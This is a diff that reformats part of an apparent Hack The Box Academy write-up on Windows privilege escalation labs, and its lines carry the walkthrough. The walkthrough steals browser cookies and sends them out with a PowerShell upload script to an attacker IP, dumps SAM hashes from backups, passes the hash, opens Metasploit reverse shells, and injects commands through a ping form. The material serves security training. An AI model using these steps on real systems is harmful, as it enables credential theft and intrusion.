 ![Figure 81.1 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/windows-privilege-escalation/p081_01.jpg)
-*_Figure 81.1 — Lab execution and output verification (Page 81)_*
+*Figure 81.1 — Lab execution and output verification (Page 81)*
 
 
 ### Pillaging
@@ -2266,7 +2402,7 @@ mRemoteNG adds bug fixes and new features to mRemote and allows you to
 view all of your remote connections in a simple yet powerful tabbed interface.
 
 ![Figure 82.1 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/windows-privilege-escalation/p082_01.jpg)
-*_Figure 82.1 — Lab execution and output verification (Page 82)_*
+*Figure 82.1 — Lab execution and output verification (Page 82)*
 
 
 > **Lab Question (Page 83)**: Find the configuration file for the application you identify and attempt to obtain the credentials for the user Grace. What is the password for the local account, Grace?
@@ -2280,11 +2416,10 @@ first we will need to find the configuration file, we can use the same
 approach we did with 'bob_adm' earlier in this module, this time with grace,
 and for the path '"C:\Users\peter\AppData\Roaming\mRemoteNG"' (the path
 of our 'mRemoteNG' application found at the a last question):
-Get-ChildItem -Path
-"C:\Users\peter\AppData\Roaming\mRemoteNG" -Recurse -
-ErrorAction SilentlyContinue -Force | Select-String -Pattern
-"grace" -ErrorAction SilentlyContinue | ForEach-Object { $_;
-""; }
+
+```powershell
+Get-ChildItem -Path "C:\Users\peter\AppData\Roaming\mRemoteNG" -Recurse -ErrorAction SilentlyContinue -Force | Select-String -Pattern "grace" -ErrorAction SilentlyContinue | ForEach-Object { $_; ""; }
+```
 
 
 Or we can go directly to the configuration file of the application 'confCons.xml',
@@ -2303,7 +2438,7 @@ z0aSNjRjr3Rilf6Xb4XQ="
 ```
 
 ![Figure 83.1 — Lab execution and output verification (Page 83)](/assets/images/posts/htb-academy/windows-privilege-escalation/p083_01.jpg)
-*_Figure 83.1 — Lab execution and output verification (Page 83)_*
+*Figure 83.1 — Lab execution and output verification (Page 83)*
 
 
 > **Lab Question (Page 84)**: Log in as Grace and find the cookies for the slacktestapp.com website. Use the cookie to log in into slacktestapp.com from a browser within the RDP session and submit the flag.
@@ -2313,12 +2448,15 @@ z0aSNjRjr3Rilf6Xb4XQ="
 
 #### Technical Methodology & Exploit Execution:
 
-lets RDP login to Grace user with the obtained credentials from the
+let's RDP login to Grace user with the obtained credentials from the
 previous question 'Grace: Princess01!'.
 Now, cookies are stored within the device – for firefox browser, we will use the
 command:
-copy $env:APPDATA\Mozilla\Firefox\Profiles\*.default-
-release\cookies.sqlite .
+
+```powershell
+copy $env:APPDATA\Mozilla\Firefox\Profiles\*.default-release\cookies.sqlite .
+```
+
 to copy the cookies from where their store in Firefox data storage files, to the
 current directory ('.', in the upcoming screenshot it will be Gracse's Documents
 folder, then we run 'ls' to confirm successful copy:
@@ -2334,14 +2472,14 @@ that I made ('python -m http.server 8080' is made to deal with downloads, not
 uploads).
 
 ![Figure 84.1 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/windows-privilege-escalation/p084_01.jpg)
-*_Figure 84.1 — Lab execution and output verification (Page 84)_*
+*Figure 84.1 — Lab execution and output verification (Page 84)*
 
 ![Figure 84.2 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/windows-privilege-escalation/p084_02.jpg)
-*_Figure 84.2 — Lab execution and output verification (Page 84)_*
+*Figure 84.2 — Lab execution and output verification (Page 84)*
 
 
 Get that python server script to the pwnbox machine, and we will call it
-'server.py' – lets run it:
+'server.py' – let's run it:
 ```bash
 python3 server.py
 ```
@@ -2369,13 +2507,13 @@ There will be some numbers displayed (probably the amount of uploaded
 bytes), when the upload is finished..
 
 ![Figure 85.1 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/windows-privilege-escalation/p085_01.jpg)
-*_Figure 85.1 — Lab execution and output verification (Page 85)_*
+*Figure 85.1 — Lab execution and output verification (Page 85)*
 
 ![Figure 85.2 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/windows-privilege-escalation/p085_02.jpg)
-*_Figure 85.2 — Lab execution and output verification (Page 85)_*
+*Figure 85.2 — Lab execution and output verification (Page 85)*
 
 ![Figure 85.3 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/windows-privilege-escalation/p085_03.jpg)
-*_Figure 85.3 — Lab execution and output verification (Page 85)_*
+*Figure 85.3 — Lab execution and output verification (Page 85)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2389,20 +2527,20 @@ slack --cookie d
 The cookie is the long string (element at index 3, counting from 0 – the long
 string of 'xoxd-……==').
 
-Now that have the cookie value, lets open Firefox at the target machine, and go
+Now that have the cookie value, let's open Firefox at the target machine, and go
 to slacktestapp.com:
 
 ![Figure 86.1 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/windows-privilege-escalation/p086_01.jpg)
-*_Figure 86.1 — Lab execution and output verification (Page 86)_*
+*Figure 86.1 — Lab execution and output verification (Page 86)*
 
 ![Figure 86.2 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/windows-privilege-escalation/p086_02.jpg)
-*_Figure 86.2 — Lab execution and output verification (Page 86)_*
+*Figure 86.2 — Lab execution and output verification (Page 86)*
 
 ![Figure 86.3 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/windows-privilege-escalation/p086_03.jpg)
-*_Figure 86.3 — Lab execution and output verification (Page 86)_*
+*Figure 86.3 — Lab execution and output verification (Page 86)*
 
 ![Figure 86.4 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/windows-privilege-escalation/p086_04.jpg)
-*_Figure 86.4 — Lab execution and output verification (Page 86)_*
+*Figure 86.4 — Lab execution and output verification (Page 86)*
 
 
 We are not logged in, on the top-right side of the browser there is a cookie
@@ -2412,10 +2550,10 @@ icon, click it, open the cookie name of 'd', and enter the cookie we got to the
 and refresh:
 
 ![Figure 87.1 — Lab execution and output verification (Page 87)](/assets/images/posts/htb-academy/windows-privilege-escalation/p087_01.jpg)
-*_Figure 87.1 — Lab execution and output verification (Page 87)_*
+*Figure 87.1 — Lab execution and output verification (Page 87)*
 
 ![Figure 87.2 — Lab execution and output verification (Page 87)](/assets/images/posts/htb-academy/windows-privilege-escalation/p087_02.jpg)
-*_Figure 87.2 — Lab execution and output verification (Page 87)_*
+*Figure 87.2 — Lab execution and output verification (Page 87)*
 
 
 > **Lab Question (Page 88)**: Log in as Jeff via RDP and find the password for the restic backups. Submit the password as the answer.
@@ -2435,13 +2573,13 @@ Right on Desktop.. this file looks interesting:
 We have the password!
 
 ![Figure 88.1 — Lab execution and output verification (Page 88)](/assets/images/posts/htb-academy/windows-privilege-escalation/p088_01.jpg)
-*_Figure 88.1 — Lab execution and output verification (Page 88)_*
+*Figure 88.1 — Lab execution and output verification (Page 88)*
 
 ![Figure 88.2 — Lab execution and output verification (Page 88)](/assets/images/posts/htb-academy/windows-privilege-escalation/p088_02.jpg)
-*_Figure 88.2 — Lab execution and output verification (Page 88)_*
+*Figure 88.2 — Lab execution and output verification (Page 88)*
 
 ![Figure 88.3 — Lab execution and output verification (Page 88)](/assets/images/posts/htb-academy/windows-privilege-escalation/p088_03.jpg)
-*_Figure 88.3 — Lab execution and output verification (Page 88)_*
+*Figure 88.3 — Lab execution and output verification (Page 88)*
 
 
 > **Lab Question (Page 89)**: Restore the directory containing the files needed to obtain the password hashes for local users. Submit the Administrator hash as the answer.
@@ -2452,7 +2590,7 @@ We have the password!
 #### Technical Methodology & Exploit Execution:
 
 continuing from where we left off, we have the password for 'restic'
-backup services in 'E:\restic', lets put it as enviorement variable with the
+backup services in 'E:\restic', let's put it as environment variable with the
 ```bash
 powershell command:
 $env:RESTIC_PASSWORD = 'Superbackup!'
@@ -2462,14 +2600,14 @@ $env:RESTIC_PASSWORD = 'Superbackup!'
 With this, every 'restic' operation we make on 'E:\restic' shall be accepted
 without password prompt.
 
-Now that we have that, lets list the repositories we have on the target
+Now that we have that, let's list the repositories we have on the target
 machine, we will use the command:
 restic.exe -r E:\restic\ snapshots
 
 
 5 snapshots, 3 of them belong to the path 'C:\Windows\System32\config' –
 where important security files are located.
-The last of which, is more updated than the others. Its ID is 'b2f5caa0' – lets
+The last of which, is more updated than the others. Its ID is 'b2f5caa0' – let's
 download it:
 restic.exe -r E:\restic\ restore b2f5caa0 --target
 C:\Restore
@@ -2479,18 +2617,18 @@ The repository was successfully restored, and it was uploaded up backup by the
 Administrator which looks promising.
 
 ![Figure 89.1 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/windows-privilege-escalation/p089_01.jpg)
-*_Figure 89.1 — Lab execution and output verification (Page 89)_*
+*Figure 89.1 — Lab execution and output verification (Page 89)*
 
 ![Figure 89.2 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/windows-privilege-escalation/p089_02.jpg)
-*_Figure 89.2 — Lab execution and output verification (Page 89)_*
+*Figure 89.2 — Lab execution and output verification (Page 89)*
 
 ![Figure 89.3 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/windows-privilege-escalation/p089_03.jpg)
-*_Figure 89.3 — Lab execution and output verification (Page 89)_*
+*Figure 89.3 — Lab execution and output verification (Page 89)*
 
 
 On 'C:\' – we now have 'Restore' folder:
 
-Lets go in there, into 'C:\Restore\C\Windows\System32\config' – a snapshot of
+Let's go in there, into 'C:\Restore\C\Windows\System32\config' – a snapshot of
 'C:\Windows\System32\config', and among other we will see those files:
 
 SAM, SECURITY , SYSTEM:
@@ -2500,16 +2638,16 @@ SAM:
 SECURITY:
 
 ![Figure 90.1 — Lab execution and output verification (Page 90)](/assets/images/posts/htb-academy/windows-privilege-escalation/p090_01.jpg)
-*_Figure 90.1 — Lab execution and output verification (Page 90)_*
+*Figure 90.1 — Lab execution and output verification (Page 90)*
 
 ![Figure 90.2 — Lab execution and output verification (Page 90)](/assets/images/posts/htb-academy/windows-privilege-escalation/p090_02.jpg)
-*_Figure 90.2 — Lab execution and output verification (Page 90)_*
+*Figure 90.2 — Lab execution and output verification (Page 90)*
 
 ![Figure 90.3 — Lab execution and output verification (Page 90)](/assets/images/posts/htb-academy/windows-privilege-escalation/p090_03.png)
-*_Figure 90.3 — Lab execution and output verification (Page 90)_*
+*Figure 90.3 — Lab execution and output verification (Page 90)*
 
 ![Figure 90.4 — Lab execution and output verification (Page 90)](/assets/images/posts/htb-academy/windows-privilege-escalation/p090_04.png)
-*_Figure 90.4 — Lab execution and output verification (Page 90)_*
+*Figure 90.4 — Lab execution and output verification (Page 90)*
 
 
 SYSTEM:
@@ -2521,20 +2659,17 @@ The SYSTEM contains the Boot Key (SYSKEY), which is used to encrypt and
 decrypt various elements in the Windows Registry, including the password
 hashes in the SAM file.
 
-Together, they can be used to obtain the hashes. Lets upload them from the
+Together, they can be used to obtain the hashes. Let's upload them from the
 target machine to the attacker pwnbox.
-We will use the same crude python server in the pwnbox and the same
-```bash
-PowerShell upload script on the target machine we used to upload Graces's
-cookies from the target machine to the attacking pwnbox machine:
+We will use the same crude python server in the pwnbox and the same PowerShell upload script on the target machine we used to upload Graces's cookies from the target machine to the attacking pwnbox machine:
+```powershell
 $filePath = ".\`<target-File>`"
 $targetUrl = "http://10.10.15.241:8080/upload"
-```
 
-\# Create a WebClient object
+# Create a WebClient object
 $webClient = New-Object System.Net.WebClient
-$webClient.Headers.Add("filename",
-[System.IO.Path]::GetFileName($filePath))
+$webClient.Headers.Add("filename", [System.IO.Path]::GetFileName($filePath))
+```
 
 \# Upload the file
 $webClient.UploadFile($targetUrl, $filePath)
@@ -2542,23 +2677,26 @@ $webClient.UploadFile($targetUrl, $filePath)
 Write-Output "File uploaded successfully"
 
 ![Figure 91.1 — Lab execution and output verification (Page 91)](/assets/images/posts/htb-academy/windows-privilege-escalation/p091_01.png)
-*_Figure 91.1 — Lab execution and output verification (Page 91)_*
+*Figure 91.1 — Lab execution and output verification (Page 91)*
 
 ![Figure 91.2 — Lab execution and output verification (Page 91)](/assets/images/posts/htb-academy/windows-privilege-escalation/p091_02.png)
-*_Figure 91.2 — Lab execution and output verification (Page 91)_*
+*Figure 91.2 — Lab execution and output verification (Page 91)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```bash
 secretsdump.py -system SYSTEM -security SECURITY -sam SAM
+```
+
 local
 and here are our hashes:
 
 ![Figure 92.1 — Lab execution and output verification (Page 92)](/assets/images/posts/htb-academy/windows-privilege-escalation/p092_01.jpg)
-*_Figure 92.1 — Lab execution and output verification (Page 92)_*
+*Figure 92.1 — Lab execution and output verification (Page 92)*
 
 ![Figure 92.2 — Lab execution and output verification (Page 92)](/assets/images/posts/htb-academy/windows-privilege-escalation/p092_02.jpg)
-*_Figure 92.2 — Lab execution and output verification (Page 92)_*
+*Figure 92.2 — Lab execution and output verification (Page 92)*
 
 
 > **Lab Question (Page 93)**: Optional. Use the hash with a Pass-The-Hash technique to log in as the Administrator. Mark DONE when complete.
@@ -2577,10 +2715,10 @@ bac9dc5b7b4bec1d83e0e9c04b477f26
 we will login and enter 'whoami' to establish proof of concept.
 
 ![Figure 93.1 — Lab execution and output verification (Page 93)](/assets/images/posts/htb-academy/windows-privilege-escalation/p093_01.jpg)
-*_Figure 93.1 — Lab execution and output verification (Page 93)_*
+*Figure 93.1 — Lab execution and output verification (Page 93)*
 
 ![Figure 93.2 — Lab execution and output verification (Page 93)](/assets/images/posts/htb-academy/windows-privilege-escalation/p093_02.jpg)
-*_Figure 93.2 — Lab execution and output verification (Page 93)_*
+*Figure 93.2 — Lab execution and output verification (Page 93)*
 
 
 ### Miscellaneous Techniques
@@ -2595,11 +2733,15 @@ we will login and enter 'whoami' to establish proof of concept.
 First, we will RDP login to the target machine with the provided
 credentials.
 Then -we open powershell and run the command:
+
+```powershell
 Get-LocalUser
+```
+
 Very quickly we can observe the cleartext password of the user 'secsvc'
 
 ![Figure 94.1 — Lab execution and output verification (Page 94)](/assets/images/posts/htb-academy/windows-privilege-escalation/p094_01.jpg)
-*_Figure 94.1 — Lab execution and output verification (Page 94)_*
+*Figure 94.1 — Lab execution and output verification (Page 94)*
 
 
 ### Windows Server
@@ -2617,26 +2759,25 @@ It will not work, the windows server 2008 machine does not fits to handly the
 newer TLS versions required for the RDP connection, we will have to perform a
 slight modification to the RDP connection command:
 ```bash
-xfreerdp /v:<Target IP> /u:<username> /p:<password> /sec:rdp
-/dynamic-resolution
+xfreerdp /v:<Target IP> /u:<username> /p:<password> /sec:rdp /dynamic-resolution
 ```
-the '/sec:rdp' means we run the conection with more basic RDP connection
+the '/sec:rdp' means we run the connection with more basic RDP connection
 rather than more advanced TLS – while being less secure, it is more compatible
 to older windows (like windows server 2008:
 
 ![Figure 95.1 — Lab execution and output verification (Page 95)](/assets/images/posts/htb-academy/windows-privilege-escalation/p095_01.jpg)
-*_Figure 95.1 — Lab execution and output verification (Page 95)_*
+*Figure 95.1 — Lab execution and output verification (Page 95)*
 
 ![Figure 95.2 — Lab execution and output verification (Page 95)](/assets/images/posts/htb-academy/windows-privilege-escalation/p095_02.png)
-*_Figure 95.2 — Lab execution and output verification (Page 95)_*
+*Figure 95.2 — Lab execution and output verification (Page 95)*
 
 ![Figure 95.3 — Lab execution and output verification (Page 95)](/assets/images/posts/htb-academy/windows-privilege-escalation/p095_03.png)
-*_Figure 95.3 — Lab execution and output verification (Page 95)_*
+*Figure 95.3 — Lab execution and output verification (Page 95)*
 
 
 And we are connected – windows server 2008:
 
-This machine also has 'C:\Tools' – lets open it up:
+This machine also has 'C:\Tools' – let's open it up:
 
 We can observe the tool 'Sherlock' – a powershell script, used for enumeration
 of missing patches for application and services, used for older versions such as
@@ -2647,39 +2788,42 @@ Suggester, which takes the results of the systeminfo command as an input, and co
 patch level of the host against the Microsoft vulnerability database to detect potential missing
 patches on the target. If an exploit exists in the Metasploit framework for the given missing
 patch, the tool will suggest it.'
-Ok now that we know what it is – lets use it. Open powershell, cd the ways to
+Ok now that we know what it is – let's use it. Open powershell, cd the ways to
 'C:\Tools'
 ```bash
 cd C:\Tools
 ```
 
 ![Figure 96.1 — Lab execution and output verification (Page 96)](/assets/images/posts/htb-academy/windows-privilege-escalation/p096_01.jpg)
-*_Figure 96.1 — Lab execution and output verification (Page 96)_*
+*Figure 96.1 — Lab execution and output verification (Page 96)*
 
 ![Figure 96.2 — Lab execution and output verification (Page 96)](/assets/images/posts/htb-academy/windows-privilege-escalation/p096_02.png)
-*_Figure 96.2 — Lab execution and output verification (Page 96)_*
+*Figure 96.2 — Lab execution and output verification (Page 96)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 Set-ExecutionPolicy bypass -Scope process
+```
+
 We will be prompted for confirmation, enter 'Y' for accept:
 
 
 Now we can run the 'Sherlock' script – we will use the sequence of commands:
-```bash
+```powershell
 Import-Module .\Sherlock.ps1
-```
 Find-AllVulns
+```
 
 ![Figure 97.1 — Lab execution and output verification (Page 97)](/assets/images/posts/htb-academy/windows-privilege-escalation/p097_01.png)
-*_Figure 97.1 — Lab execution and output verification (Page 97)_*
+*Figure 97.1 — Lab execution and output verification (Page 97)*
 
 ![Figure 97.2 — Lab execution and output verification (Page 97)](/assets/images/posts/htb-academy/windows-privilege-escalation/p097_02.png)
-*_Figure 97.2 — Lab execution and output verification (Page 97)_*
+*Figure 97.2 — Lab execution and output verification (Page 97)*
 
 ![Figure 97.3 — Lab execution and output verification (Page 97)](/assets/images/posts/htb-academy/windows-privilege-escalation/p097_03.png)
-*_Figure 97.3 — Lab execution and output verification (Page 97)_*
+*Figure 97.3 — Lab execution and output verification (Page 97)*
 
 
 There are several possible vulnerabilities, which their 'VulnStatus' is stated as
@@ -2696,7 +2840,7 @@ student'), that shell will run on 32bit process, we will migrate the shell to a
 ```bash
 exploit, open SYSTEM privileges second reverse shell.
 ```
-Ok lets start with the first – ordinary (normal privileged) reverse shell – lets
+Ok let's start with the first – ordinary (normal privileged) reverse shell – let's
 open Metasploit with 'sudo msfconsole' (important, use sudo! As we will deal
 with privileged ports) on our attacking pwnbox, and enter the following
 settings:
@@ -2715,7 +2859,7 @@ exploit
 ```
 
 ![Figure 98.1 — Lab execution and output verification (Page 98)](/assets/images/posts/htb-academy/windows-privilege-escalation/p098_01.jpg)
-*_Figure 98.1 — Lab execution and output verification (Page 98)_*
+*Figure 98.1 — Lab execution and output verification (Page 98)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2727,43 +2871,46 @@ getuid
 to get the current user:
 
 ![Figure 99.1 — Lab execution and output verification (Page 99)](/assets/images/posts/htb-academy/windows-privilege-escalation/p099_01.jpg)
-*_Figure 99.1 — Lab execution and output verification (Page 99)_*
+*Figure 99.1 — Lab execution and output verification (Page 99)*
 
 ![Figure 99.2 — Lab execution and output verification (Page 99)](/assets/images/posts/htb-academy/windows-privilege-escalation/p099_02.png)
-*_Figure 99.2 — Lab execution and output verification (Page 99)_*
+*Figure 99.2 — Lab execution and output verification (Page 99)*
 
 ![Figure 99.3 — Lab execution and output verification (Page 99)](/assets/images/posts/htb-academy/windows-privilege-escalation/p099_03.jpg)
-*_Figure 99.3 — Lab execution and output verification (Page 99)_*
+*Figure 99.3 — Lab execution and output verification (Page 99)*
 
 ![Figure 99.4 — Lab execution and output verification (Page 99)](/assets/images/posts/htb-academy/windows-privilege-escalation/p099_04.jpg)
-*_Figure 99.4 — Lab execution and output verification (Page 99)_*
+*Figure 99.4 — Lab execution and output verification (Page 99)*
 
 
 We are htb-student. We need to proceed to escalate our privileges, as planned
 above.
 We will do it by 'migrating' our shell from the current process it is running on –
 to a 64bit process (which is required – else the exploit won't work).
-First lets see our current process ID:
+First let's see our current process ID:
 getpid
 
 
 Its 2248.
 
-Now lets see our running process:
+Now let's see our running process:
+
+```bash
 ps
+```
 
 
 *
 *
 
 ![Figure 100.1 — Lab execution and output verification (Page 100)](/assets/images/posts/htb-academy/windows-privilege-escalation/p100_01.jpg)
-*_Figure 100.1 — Lab execution and output verification (Page 100)_*
+*Figure 100.1 — Lab execution and output verification (Page 100)*
 
 ![Figure 100.2 — Lab execution and output verification (Page 100)](/assets/images/posts/htb-academy/windows-privilege-escalation/p100_02.jpg)
-*_Figure 100.2 — Lab execution and output verification (Page 100)_*
+*Figure 100.2 — Lab execution and output verification (Page 100)*
 
 ![Figure 100.3 — Lab execution and output verification (Page 100)](/assets/images/posts/htb-academy/windows-privilege-escalation/p100_03.jpg)
-*_Figure 100.3 — Lab execution and output verification (Page 100)_*
+*Figure 100.3 — Lab execution and output verification (Page 100)*
 
 
 We will look on the processes whose Arch says x64 – in theory every process
@@ -2774,7 +2921,7 @@ migrate 2776
 to performs the process migration:
 
 Now our shell is running on 64bit process, we can proceed from the exploit.
-Now lets run 'background' to return to the Metasploit CLI (without closing our
+Now let's run 'background' to return to the Metasploit CLI (without closing our
 session, that will be in the background):
 
 And then on the CLI we run the following settings:
@@ -2792,31 +2939,33 @@ exploit
 ```
 
 ![Figure 101.1 — Lab execution and output verification (Page 101)](/assets/images/posts/htb-academy/windows-privilege-escalation/p101_01.jpg)
-*_Figure 101.1 — Lab execution and output verification (Page 101)_*
+*Figure 101.1 — Lab execution and output verification (Page 101)*
 
 ![Figure 101.2 — Lab execution and output verification (Page 101)](/assets/images/posts/htb-academy/windows-privilege-escalation/p101_02.jpg)
-*_Figure 101.2 — Lab execution and output verification (Page 101)_*
+*Figure 101.2 — Lab execution and output verification (Page 101)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 type C:\Users\Administrator\Desktop\flag.txt
+```
 
 
 *Note – there are probably more exploits out there found on 'Sherlock' tools
 that are exploitable, but for this writeup one method is enough. *
 
 ![Figure 102.1 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/windows-privilege-escalation/p102_01.jpg)
-*_Figure 102.1 — Lab execution and output verification (Page 102)_*
+*Figure 102.1 — Lab execution and output verification (Page 102)*
 
 ![Figure 102.2 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/windows-privilege-escalation/p102_02.jpg)
-*_Figure 102.2 — Lab execution and output verification (Page 102)_*
+*Figure 102.2 — Lab execution and output verification (Page 102)*
 
 ![Figure 102.3 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/windows-privilege-escalation/p102_03.jpg)
-*_Figure 102.3 — Lab execution and output verification (Page 102)_*
+*Figure 102.3 — Lab execution and output verification (Page 102)*
 
 ![Figure 102.4 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/windows-privilege-escalation/p102_04.jpg)
-*_Figure 102.4 — Lab execution and output verification (Page 102)_*
+*Figure 102.4 — Lab execution and output verification (Page 102)*
 
 
 ### Windows Desktop Versions
@@ -2839,54 +2988,63 @@ will do the job:
 
 Well this machine also has 'C:\Tools':
 
-And it has the same 'Sherlock' enumeration script for vulnerabilities, lets use it.
+And it has the same 'Sherlock' enumeration script for vulnerabilities, let's use it.
 We run on powershell on the path the same sequence of commands we did on
 the previous section to run sherlock:
 
 ![Figure 103.1 — Lab execution and output verification (Page 103)](/assets/images/posts/htb-academy/windows-privilege-escalation/p103_01.jpg)
-*_Figure 103.1 — Lab execution and output verification (Page 103)_*
+*Figure 103.1 — Lab execution and output verification (Page 103)*
 
 ![Figure 103.2 — Lab execution and output verification (Page 103)](/assets/images/posts/htb-academy/windows-privilege-escalation/p103_02.png)
-*_Figure 103.2 — Lab execution and output verification (Page 103)_*
+*Figure 103.2 — Lab execution and output verification (Page 103)*
 
 ![Figure 103.3 — Lab execution and output verification (Page 103)](/assets/images/posts/htb-academy/windows-privilege-escalation/p103_03.jpg)
-*_Figure 103.3 — Lab execution and output verification (Page 103)_*
+*Figure 103.3 — Lab execution and output verification (Page 103)*
 
 
+```powershell
 Set-ExecutionPolicy bypass -Scope process
-```bash
-Import-Module .\Sherlock.ps1
 ```
+
+```powershell
+Import-Module .\Sherlock.ps1
 Find-AllVulns
+```
 
 
 *
 *
 
 ![Figure 104.1 — Lab execution and output verification (Page 104)](/assets/images/posts/htb-academy/windows-privilege-escalation/p104_01.png)
-*_Figure 104.1 — Lab execution and output verification (Page 104)_*
+*Figure 104.1 — Lab execution and output verification (Page 104)*
 
 ![Figure 104.2 — Lab execution and output verification (Page 104)](/assets/images/posts/htb-academy/windows-privilege-escalation/p104_02.png)
-*_Figure 104.2 — Lab execution and output verification (Page 104)_*
+*Figure 104.2 — Lab execution and output verification (Page 104)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 type C:\Users\Administrator\Desktop\flag.txt
+```
 
 
 *we can also redirect the output to a file with the command
+
+```powershell
 type C:\Users\Administrator\Desktop\flag.txt > flag.txt
+```
+
 for easier coping the flag's content*
 
 ![Figure 105.1 — Lab execution and output verification (Page 105)](/assets/images/posts/htb-academy/windows-privilege-escalation/p105_01.png)
-*_Figure 105.1 — Lab execution and output verification (Page 105)_*
+*Figure 105.1 — Lab execution and output verification (Page 105)*
 
 ![Figure 105.2 — Lab execution and output verification (Page 105)](/assets/images/posts/htb-academy/windows-privilege-escalation/p105_02.png)
-*_Figure 105.2 — Lab execution and output verification (Page 105)_*
+*Figure 105.2 — Lab execution and output verification (Page 105)*
 
 ![Figure 105.3 — Lab execution and output verification (Page 105)](/assets/images/posts/htb-academy/windows-privilege-escalation/p105_03.png)
-*_Figure 105.3 — Lab execution and output verification (Page 105)_*
+*Figure 105.3 — Lab execution and output verification (Page 105)*
 
 
 ### Capstone: Skills Assessment
@@ -2900,7 +3058,7 @@ for easier coping the flag's content*
 
 the first thing we will notice that there no provided credentials to the
 target machine, it means no RDP login as initial step.
-Lets nmap the target machine – we will use the command:
+Let's nmap the target machine – we will use the command:
 ```bash
 nmap 10.129.225.46 -sV -p- -Pn
 ```
@@ -2909,22 +3067,22 @@ and -p- means to scan all ports. *
 
 Ok so our target is, as expected – a windows machine. we have RDP service on,
 and http as well.
-As the RDP requires credentials, lets try inspecting the http:
-Lets open the browser and enter 'http://`<target-IP>`/':
+As the RDP requires credentials, let's try inspecting the http:
+Let's open the browser and enter 'http://`<target-IP>`/':
 
 ![Figure 106.1 — Lab execution and output verification (Page 106)](/assets/images/posts/htb-academy/windows-privilege-escalation/p106_01.jpg)
-*_Figure 106.1 — Lab execution and output verification (Page 106)_*
+*Figure 106.1 — Lab execution and output verification (Page 106)*
 
 ![Figure 106.2 — Lab execution and output verification (Page 106)](/assets/images/posts/htb-academy/windows-privilege-escalation/p106_02.jpg)
-*_Figure 106.2 — Lab execution and output verification (Page 106)_*
+*Figure 106.2 — Lab execution and output verification (Page 106)*
 
 
 We get to this connection tester, where we are expected to enter IP
-Lets test it with a simple localhost '127.0.0.1':
+Let's test it with a simple localhost '127.0.0.1':
 
 That's fine enough, 2 packets were sent, 2 received, 100% success rate.
 
-Lets add the flag '-n 1' to send a single packet:
+Let's add the flag '-n 1' to send a single packet:
 
 Success, 1 packet was sent.
 
@@ -2933,7 +3091,7 @@ concatenate it to the word ping so our user input of '127.0.0.1 -n 1' the server
 does the concatenation of 'ping' + '127.0.0.1 -n 1' →  'ping 127.0.0.1 -n 1' and
 runs the command in its systems.
 
-We can easily abuse such a mechanism with a command injection – lets try this
+We can easily abuse such a mechanism with a command injection – let's try this
 input to check the theory '127.0.0.1 -n 1 && whoami' – the input will ping the
 localhost once, then run 'whoami' and give us the user who runs the
 commands within the target machine:
@@ -2945,29 +3103,29 @@ command that we will run is:
 127.0.0.1 -n 1 && wmic qfe list brief /format:table
 
 ![Figure 107.1 — Lab execution and output verification (Page 107)](/assets/images/posts/htb-academy/windows-privilege-escalation/p107_01.jpg)
-*_Figure 107.1 — Lab execution and output verification (Page 107)_*
+*Figure 107.1 — Lab execution and output verification (Page 107)*
 
 ![Figure 107.2 — Lab execution and output verification (Page 107)](/assets/images/posts/htb-academy/windows-privilege-escalation/p107_02.jpg)
-*_Figure 107.2 — Lab execution and output verification (Page 107)_*
+*Figure 107.2 — Lab execution and output verification (Page 107)*
 
 ![Figure 107.3 — Lab execution and output verification (Page 107)](/assets/images/posts/htb-academy/windows-privilege-escalation/p107_03.jpg)
-*_Figure 107.3 — Lab execution and output verification (Page 107)_*
+*Figure 107.3 — Lab execution and output verification (Page 107)*
 
 
 ![Figure 108.1 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/windows-privilege-escalation/p108_01.png)
-*_Figure 108.1 — Lab execution and output verification (Page 108)_*
+*Figure 108.1 — Lab execution and output verification (Page 108)*
 
 ![Figure 108.2 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/windows-privilege-escalation/p108_02.png)
-*_Figure 108.2 — Lab execution and output verification (Page 108)_*
+*Figure 108.2 — Lab execution and output verification (Page 108)*
 
 ![Figure 108.3 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/windows-privilege-escalation/p108_03.png)
-*_Figure 108.3 — Lab execution and output verification (Page 108)_*
+*Figure 108.3 — Lab execution and output verification (Page 108)*
 
 
 Now, those hotfixes are referred by Microsoft as 'Knowledge Base' – or KB. And
 in our command we request the WMI for 'update codes' – about installed
 updates (hotfixes) for Windows.
-Now that we analyzed the command – lets run it and present the output:
+Now that we analyzed the command – let's run it and present the output:
 
 We can see the answer we seek is '3199986&3200970'.
 Here is more beautified format of the output:
@@ -2981,13 +3139,13 @@ InstallDate, Name, ServicePackInEffect, and Status are either empty or not
 provided in this output.
 
 ![Figure 109.1 — Lab execution and output verification (Page 109)](/assets/images/posts/htb-academy/windows-privilege-escalation/p109_01.png)
-*_Figure 109.1 — Lab execution and output verification (Page 109)_*
+*Figure 109.1 — Lab execution and output verification (Page 109)*
 
 ![Figure 109.2 — Lab execution and output verification (Page 109)](/assets/images/posts/htb-academy/windows-privilege-escalation/p109_02.jpg)
-*_Figure 109.2 — Lab execution and output verification (Page 109)_*
+*Figure 109.2 — Lab execution and output verification (Page 109)*
 
